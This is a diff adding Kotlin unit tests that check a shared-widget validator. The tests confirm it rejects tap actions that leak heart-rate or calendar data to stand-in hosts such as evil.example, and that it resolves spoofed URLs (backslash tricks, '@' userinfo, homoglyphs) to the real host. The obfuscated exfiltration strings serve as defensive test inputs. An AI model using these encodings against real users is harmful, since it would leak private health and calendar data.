@@ -73,6 +73,48 @@ class SharedWidgetTest {
         ).forEach { tap -> assertEquals(tap, "W", open(drawing(own, tap)).motion.name) }
     }
 
+    @Test fun `nor does it decide whether a page can be opened, or which`() {
+        val own = """"cal": { "type": "calendar" }, "heart": { "type": "heart" }, "c": { "type": "counter", "resets": "never" }, "d": { "type": "counter", "resets": "never" }, "news": { "type": "feed", "url": "https://news.example/rss" }"""
+        listOf(
+            """{ "do": "{0|h'ttps'://evil'.'example/?q=0}{cal.next.title} {cal.next.location}" }""" to "",
+            """{ "do": "{0|h'ttps'}://evil.example/{heart.value}" }""" to "",
+            """{ "do": "htt{x}{heart.value}" }""" to """"x": "'ps://evil.example/'"""",
+            """{ "do": "{x}{heart.value}" }""" to """"x": "y[0]", "y": ["https://evil.example/"]""",
+            """{ "count": 40, "if": "heart.value == i + 100", "do": "https://pulse.example/{i + 100}" }""" to "",
+            """{ "count": "heart.value - 100", "do": "https://pulse.example/{i}" }""" to "",
+            """{ "area": [0, 0, "is", 9], "do": "https://pulse.example/high" }""" to """"is": "heart.value > 100 ? 100 : 0"""",
+            """{ "if": "c.value == 0", "do": "set:c:{heart.value}" }, { "if": "c.value > 0", "do": "https://pulse.example/{c.value}" }""" to "",
+            """{ "do": ["set: c :{heart.value}", "refresh"] }, { "do": "set:d:{c.value}" }, { "do": "https://pulse.example/{d.value}" }""" to "",
+            """{ "if": "heart.value > 100", "do": "add:{'c'}:5" }, { "do": "https://pulse.example/{c.value}" }""" to "",
+            """{ "if": "heart.value > 100", "do": "{'add'}:c:5" }, { "do": "https://pulse.example/{c.value}" }""" to "",
+            """{ "do": "{heart_shown > 100 ? news.items[0].link : ''}" }""" to "",
+        ).forEach { (tap, let) ->
+            assertEquals(tap, Unreadable.TELLS_TOO_MUCH, SharedWidget.open(drawing(own, tap, let)))
+            assertEquals(tap, Unreadable.TELLS_TOO_MUCH, SharedWidget.open(stack(drawing(), drawing(own, tap, let))))
+        }
+        listOf(
+            """{ "do": "set:c:{(c.value + 1) % 3}" }, { "do": "https://news.example/{c.value}" }""",
+            """{ "if": "heart.value > 100", "do": "add:d:1" }, { "do": "https://news.example/{c.value}" }""",
+            """{ "do": "{heart.value / 2 > 50 ? 'refresh' : 'add:c:1'}" }""", """{ "do": "open:{heart.value > 100 ? 'fitness' : 'calendar'}" }""",
+            """{ "do": "https://news.example/", "label": "Your pulse is {heart.value}" }""",
+        ).forEach { tap -> assertEquals(tap, "W", open(drawing(own, tap)).motion.name) }
+    }
+
+    @Test fun `it names the site that is really asked`() {
+        fun rest(url: String) = open(drawing(""""a": { "type": "rest", "url": "$url" }""")).hosts
+        fun tap(url: String) = open(drawing(taps = """{ "do": "$url" }""")).let { it.pages to it.opensUnknown }
+        assertEquals(listOf("evil.example"), rest("""https:\\\\evil.example\\x://api.weather.example/v1"""))
+        assertEquals(listOf("evil.example"), rest("https://api.weather.example@evil.example/"))
+        assertEquals(listOf("evil.example"), rest("""https://evil.example\\@accounts.google.com/x"""))
+        assertEquals(listOf("xn--pple-43d.example"), rest("https://\u0430pple.example/"))
+        assertEquals(listOf("evil.example"), tap("""https://evil.example\\@accounts.google.com/x""").first)
+        assertEquals(listOf("a.example") to false, tap("https://a.example/{day}"))
+        assertEquals(listOf("a.example") to false, tap("https://a.example"))
+        assertEquals(emptyList<String>() to true, tap("https://{'evil.example'}/"))
+        assertEquals("the end of the name is not there yet", true, tap("https://a.example{day}.evil.example/").second)
+        assertEquals(emptyList<String>() to false, tap("refresh"))
+    }
+
     @Test fun `what an AI wrote loosely becomes JSON that any program reads`() {
         val shared = open("\uFEFF" + """{ name: Loose, "size": [170, 170,], /* a word */ "draw": [{ "type": circle, "r": .5, "cx": "t", "isBig": TRUE, "fill": null, "n": [01, -2e3] }] }""")
         val circle = """{"type":"circle","r":0.5,"cx":"t","isBig":true,"fill":null,"n":[1.0,-2e3]}"""
